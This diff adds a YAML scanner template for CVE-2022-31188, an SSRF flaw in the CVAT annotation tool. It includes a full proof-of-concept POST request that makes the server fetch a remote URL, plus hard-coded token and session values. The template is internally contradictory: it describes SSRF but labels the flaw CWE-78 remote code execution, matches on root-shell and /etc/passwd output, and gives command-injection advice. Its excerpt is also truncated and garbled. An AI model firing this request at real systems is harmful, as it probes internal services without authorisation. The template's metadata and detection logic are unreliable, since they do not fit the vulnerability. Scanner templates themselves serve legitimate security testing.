@@ -1,0 +1,146 @@
+Id:
+VulnIde: 'vuln-Tss-5505'
+Name: 'cvat服务端请求伪造漏洞（CVE-2022-31188）'
+CVEId: 'CVE-2022-31188'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/api/v1/tasks/2/data'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:97.0) Gecko/20100101 Firefox/97.0
+      Accept: application/json, text/plain, */*
+      Authorization: Token 06d88f739a10c7533991d8010761df721b790b7
+      X-CSRFTOKEN: 65s9UwX36e9v8FyiJi0KEzgMigJ5pusEK7dU4KSqgCajSBAYQxKDYCOEVBUhnIGV
+      Content-Type: multipart/form-data; boundary=-----------------------------251652214142138553464236533436
+      Referer: http://localhost:8080/tasks/create
+      Cookie: csrftoken=65s9UwX36e9v8FyiJi0KEzgMigJ5pusEK7dU4KSqgCajSBAYQxKDYCOEVBUhnIGv; sessionid=dzks19fhlfan8fgq0j8j5toyrh49dned
+    PostData: |-
+      -----------------------------251652214142138553464236533436
+      Content-Disposition: form-data; name="remote files[0]"
+      http://localhost:8081
+      -----------------------------251652214142138553464236533436
+      Content-Disposition: form-data; name=" image quality"
+      170
+      -----------------------------251652214142138553464236533436
+      Content-Disposition: form-data; name="use zip chunks"
+      true
+      -----------------------------251652214142138553464236533436
+      Content-Disposition: form-data; name="use cache"
+      true
+      -----------------------------251652214142138553464236533436--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】cvat服务端请求伪造漏洞（CVE-2022-31188）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2022-31188%3Cbr%3E
+  UTE-2022-31188 - OpenCV CVAT（计算机视觉注释工具）SSRF%3C/p%3E
+  %3Cp%3ECVAT是由英特尔开发的开源计算机视觉注释工具。%3Cbr%3E
+  任何具有“任务创建”授权的用户都可以通过发送恶意的HTTP请求并访问系统上其他开放端口来触发SSRF漏洞。%3C/p%3E
+  %3Cp%3E该漏洞已通过CVAT的2.0.0更新修复。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/v1/tasks/2/data HTTP/1.1
+  Host: localhost:8080
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:97.0) Gecko/20100101 Firefox/97.0
+  Accept: application/json, text/plain, */*
+  Accept-Language:en-US,en;q=0.5
+  Accept-Encoding: gzip, deflate
+  Authorization: Token 06d88f739a10c7533991d8010761df721b790b7
+  X-CSRFTOKEN:65s9UwX36e9v8FyiJi0KEzgMigJ5pusEK7dU4KSqgCajSBAYQxKDYCOEVBUhnIGV
+  Content-Type: multipart/form-data; boundary=-----------------------------251652214142138553464236533436
+  Content-Length: 569
+  Origin: http://localhost:8080
+  Connection: close
+  Referer:http://localhost:8080/tasks/create
+  Cookie: csrftoken=65s9UwX36e9v8FyiJi0KEzgMigJ5pusEK7dU4KSqgCajSBAYQxKDYCOEVBUhnIGv; sessionid=dzks19fhlfan8fgq0j8j5toyrh49dned
+  Sec-Fetch-Dest: empty
+  Sec-Fetch-Mode: cors
+  Sec-Fetch-Site: same-origin
+  -----------------------------251652214142138553464236533436
+  Content-Disposition: form-data; name="remote files[0
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9457）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109457
+  https://github.com/emirpolatt/CVE-2022-31188
+  https://nvd.nist.gov/vuln/detail/CVE-2022-31188
+  https://nvd.nist.gov/vuln/detail/CVE-2022-31188%3C/a%3E%3C/li%3E
+  https://github.com/opencv/cvat/security/advisories/GHSA-69qq-p6vh-xjqj
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: cvat服务端请求伪造漏洞（CVE-2022-31188）
+    Description: |
+      【语料描述】cvat服务端请求伪造漏洞（CVE-2022-31188）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2022-31188%3Cbr%3E
+      UTE-2022-31188 - OpenCV CVAT（计算机视觉注释工具）SSRF%3C/p%3E
+      %3Cp%3ECVAT是由英特尔开发的开源计算机视觉注释工具。%3Cbr%3E
+      任何具有“任务创建”授权的用户都可以通过发送恶意的HTTP请求并访问系统上其他开放端口来触发SSRF漏洞。%3C/p%3E
+      %3Cp%3E该漏洞已通过CVAT的2.0.0更新修复。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/v1/tasks/2/data HTTP/1.1
+      Host: localhost:8080
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:97.0) Gecko/20100101 Firefox/97.0
+      Accept: application/json, text/plain, */*
+      Accept-Language:en-US,en;q=0.5
+      Accept-Encoding: gzip, deflate
+      Authorization: Token 06d88f739a10c7533991d8010761df721b790b7
+      X-CSRFTOKEN:65s9UwX36e9v8FyiJi0KEzgMigJ5pusEK7dU4KSqgCajSBAYQxKDYCOEVBUhnIGV
+      Content-Type: multipart/form-data; boundary=-----------------------------251652214142138553464236533436
+      Content-Length: 569
+      Origin: http://localhost:8080
+      Connection: close
+      Referer:http://localhost:8080/tasks/create
+      Cookie: csrftoken=65s9UwX36e9v8FyiJi0KEzgMigJ5pusEK7dU4KSqgCajSBAYQxKDYCOEVBUhnIGv; sessionid=dzks19fhlfan8fgq0j8j5toyrh49dned
+      Sec-Fetch-Dest: empty
+      Sec-Fetch-Mode: cors
+      Sec-Fetch-Site: same-origin
+      -----------------------------251652214142138553464236533436
+      Content-Disposition: form-data; name="remote files[0
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9457）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9457)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9457). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
